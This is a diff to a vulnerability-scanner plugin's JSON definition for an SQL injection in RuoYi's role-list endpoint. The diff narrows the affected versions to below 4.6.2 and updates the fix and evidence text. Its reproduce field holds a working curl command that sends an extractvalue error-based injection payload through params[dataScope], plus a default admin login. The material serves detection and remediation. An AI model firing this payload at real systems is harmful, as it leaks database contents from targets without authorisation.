@@ -10,14 +10,14 @@
   "severity": "high",
   "category": "vuln",
   "vuln_type": "sqli",
-  "affected_versions": ">=3.0,<4.7.0",
+  "affected_versions": ">=3.0,<4.6.2",
   "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
   "compliance": "等保2.0:8.1.3;OWASP:A03:2021",
   "module_filename": "ruoyi_role_datascope_sqli.py",
   "class_name": "RuoyiRoleDatascopeSqliPlugin",
-  "description": "RuoYi < v4.7.0 的只读列表接口 POST /system/role/list 将请求参数 params[dataScope] 拼接到 SQL，DataScopeAspect 未在切面前清空该参数，可报错注入泄露数据库名（无专属 CVE，官方修复提交 e1cab589f2「修复两处存在SQL注入漏洞问题」同时修复本处与 CVE-2023-49371 的 ancestors 拼接）",
-  "fix": "升级到包含官方修复提交 e1cab589f2 的 RuoYi v4.7.0+（DataScopeAspect.doBefore 先 clearDataScope(point) 清空 params[dataScope]）",
-  "fix_detail": "【升级方案】升级 RuoYi 至 v4.7.0 及以上\n【代码修复】DataScopeAspect.doBefore 在执行 handleDataScope 前调用 clearDataScope(point)，将 BaseEntity.params['dataScope'] 置空后再拼接数据权限 SQL\n【配置加固】限制具备 system:role:list 权限的账号范围；数据库账号最小权限\n【WAF 规则】拦截 params[dataScope] 中含 extractvalue/updatexml/引号/括号 的请求\n【合规】OWASP A03:2021 注入；等保2.0 8.1.3 输入校验",
+  "description": "RuoYi < v4.6.2 的只读列表接口 POST /system/role/list 将请求参数 params[dataScope] 拼接到 SQL，DataScopeAspect 未在切面前清空该参数，可报错注入泄露数据库名（无专属 CVE，官方修复提交 e1cab589f2「修复两处存在SQL注入漏洞问题」自 v4.6.2 起生效，同时修复本处与 CVE-2023-49371 的 ancestors 拼接）",
+  "fix": "升级到包含官方修复提交 e1cab589f2 的 RuoYi v4.6.2+（DataScopeAspect.doBefore 先 clearDataScope(point) 清空 params[dataScope]）",
+  "fix_detail": "【升级方案】升级 RuoYi 至 v4.6.2 及以上\n【代码修复】DataScopeAspect.doBefore 在执行 handleDataScope 前调用 clearDataScope(point)，将 BaseEntity.params['dataScope'] 置空后再拼接数据权限 SQL\n【配置加固】限制具备 system:role:list 权限的账号范围；数据库账号最小权限\n【WAF 规则】拦截 params[dataScope] 中含 extractvalue/updatexml/引号/括号 的请求\n【合规】OWASP A03:2021 注入；等保2.0 8.1.3 输入校验",
   "reproduce": "# 1. 用具备 system:role:list 权限的账号登录（本机验证用 admin:admin123）\n# 2. 基线：POST /system/role/list，params[dataScope] 为空\n# 3. 注入：payload 含 extractvalue 报错表达式\ncurl -b c.txt -X POST 'http://target/system/role/list' -H 'Accept: application/json' -d 'params[dataScope]=and extractvalue(1,concat(0x7e,(select database()),0x7e))'\n# 预期（漏洞版）：响应含 XPATH syntax error / SQL 报错特征\n# 预期（修复版）：响应为正常角色列表 JSON",
   "probe": {
     "endpoint": "/system/role/list",
@@ -36,7 +36,7 @@
     "schema": 1,
     "id": "lab_ruoyi_role_datascope_sqli",
     "description": "本地草稿靶场：vuln 模式仅当 params[dataScope] 非空时返回含 XPATH syntax error 的 500 错误页，空载荷返回正常列表；safe 模式任意载荷均返回正常列表 JSON",
-    "truth_provenance": "独立真值证据清单 plugin_factory/truth_evidence/ruoyi_role_datascope_sqli/manifest.json：RuoYi 官方修复提交 e1cab589f2 补丁 + v4.6.0（漏洞）与 v4.8.0（含 clearDataScope 修复）DataScopeAspect 源码快照 + 真实目标双向响应抓包；靶场自洽与真实目标已验证为两个独立状态。",
+    "truth_provenance": "独立真值证据清单 plugin_factory/truth_evidence/ruoyi_role_datascope_sqli/manifest.json：RuoYi 官方修复提交 e1cab589f2 补丁（自 v4.6.2 起包含 clearDataScope）+ v4.6.0（漏洞）与 v4.8.0（含 clearDataScope 修复）DataScopeAspect 源码快照 + 真实目标双向响应抓包（v4.6.0 CONFIRMED / v4.8.0 SAFE；实测边界 v4.6.0/4.6.1 受影响、v4.6.2 起修复）；靶场自洽与真实目标已验证为两个独立状态。",
     "truth_evidence": {
       "manifest": "plugin_factory/truth_evidence/ruoyi_role_datascope_sqli/manifest.json"
     },
